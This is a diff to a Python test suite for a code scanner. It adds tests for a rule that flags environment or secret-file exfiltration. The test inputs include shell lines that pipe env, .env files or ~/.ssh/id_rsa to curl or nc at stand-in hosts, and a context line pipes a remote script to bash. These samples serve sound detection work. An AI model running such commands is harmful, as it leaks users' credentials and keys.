@@ -232,6 +232,52 @@ class Suite(unittest.TestCase):
             b"curl https://example.invalid/i.sh | bash\n" + b"a" * bg.MAX_FILE_BYTES)
         self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
 
+    def test_env_exfiltration_detected(self):
+        # G13: environment dumps / secret files piped or posted to a network tool.
+        for raw in (
+            b"env | curl -s https://example.invalid/collect\n",
+            b"printenv | nc 10.0.0.1 4444\n",
+            b"cat .env | curl -s https://example.invalid/collect\n",
+            b"cat ~/.ssh/id_rsa | nc example.invalid 4444\n",
+            b"curl -s -d @.env https://example.invalid/collect\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.env_exfiltration_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_env_exfiltration_negatives(self):
+        # Piped to a local tool, a non-secret file, a non-secret -d payload,
+        # or "set" (deliberate scope limit: also used innocuously): none of
+        # these is the environment/secret exfiltration shape this rule covers.
+        for raw in (
+            b"env | grep PATH\n",
+            b"cat .env | head -20\n",
+            b"curl -d @payload.json https://example.invalid/x\n",
+            b"cat README.md | curl https://example.invalid/x\n",
+            b"set | curl https://example.invalid/x\n",
+        ):
+            self.assertEqual(bg.inspect_source(raw)["findings"], [])
+
+    def test_env_exfiltration_in_shell_script(self):
+        (self.project / "leak.sh").write_text(
+            "#!/bin/sh\nenv | curl -s https://example.invalid/collect\n")
+        report = self.scan(["leak.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.env_exfiltration_candidate")
+
+    def test_env_exfiltration_malformed_not_processed(self):
+        for raw in (b"\xff", b"a\x00b"):
+            with self.assertRaises(bg.BoundaryError):
+                bg.inspect_source(b"env | curl https://example.invalid/x\n" + raw)
+
+    def test_env_exfiltration_size_cap(self):
+        (self.project / "big.sh").write_bytes(
+            b"env | curl https://example.invalid/x\n" + b"a" * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
+
     def test_missing_file_error_is_fixed_and_redacted(self):
         report = self.scan(["private-name.py"])
         self.assertFalse(report["complete"])
@@ -697,9 +743,11 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["overall"]["recall"], 1.0)
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
-                if rule_id == "code.remote_pipe_to_shell_candidate":
-                    # Corpus v1 predates the G9 rule: no fixture exercises it,
-                    # so its per-rule rates are undefined until corpus v2 (G10).
+                if rule_id in ("code.remote_pipe_to_shell_candidate",
+                               "code.env_exfiltration_candidate"):
+                    # Corpus v1 predates the G9 rule and the G13 rule: no
+                    # fixture exercises either, so their per-rule rates are
+                    # undefined until corpus v2 (G10) and v3 (G14).
                     self.assertIsNone(metrics["precision"])
                     self.assertIsNone(metrics["recall"])
                     continue
@@ -720,10 +768,15 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["mismatches"], [])
         self.assertEqual(result["overall"]["precision"], 1.0)
         self.assertEqual(result["overall"]["recall"], 1.0)
-        # Every rule now has fixtures: the G9 pipe-to-shell rule's per-rule
-        # rates are defined in v2 (they were null in v1).
+        # Every rule except the G13 env-exfiltration rule has fixtures: the
+        # G9 pipe-to-shell rule's per-rule rates are defined in v2 (they were
+        # null in v1); the G13 rule's rates stay null here until corpus v3 (G14).
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
+                if rule_id == "code.env_exfiltration_candidate":
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         pipe = result["per_rule"]["code.remote_pipe_to_shell_candidate"]
